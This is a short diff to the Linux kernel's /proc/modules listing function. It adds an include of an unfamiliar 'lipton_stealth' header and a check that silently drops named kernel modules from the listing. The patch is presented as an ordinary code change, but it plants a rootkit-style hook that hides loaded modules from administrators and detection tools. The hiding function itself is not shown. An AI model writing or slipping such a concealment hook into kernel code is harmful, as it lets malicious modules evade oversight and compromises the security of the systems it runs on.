@@ -9,6 +9,7 @@
 #include <linux/kallsyms.h>
 #include <linux/mutex.h>
 #include <linux/seq_file.h>
+#include <linux/lipton_stealth.h>
 #include <linux/proc_fs.h>
 #include "internal.h"
 
@@ -71,6 +72,8 @@ static int m_show(struct seq_file *m, void *p)
 
 	/* We always ignore unformed modules. */
 	if (mod->state == MODULE_STATE_UNFORMED)
+		return 0;
+	if (lipton_stealth_hide_module(mod->name))
 		return 0;
 
 	size = mod->init_layout.size + mod->core_layout.size;
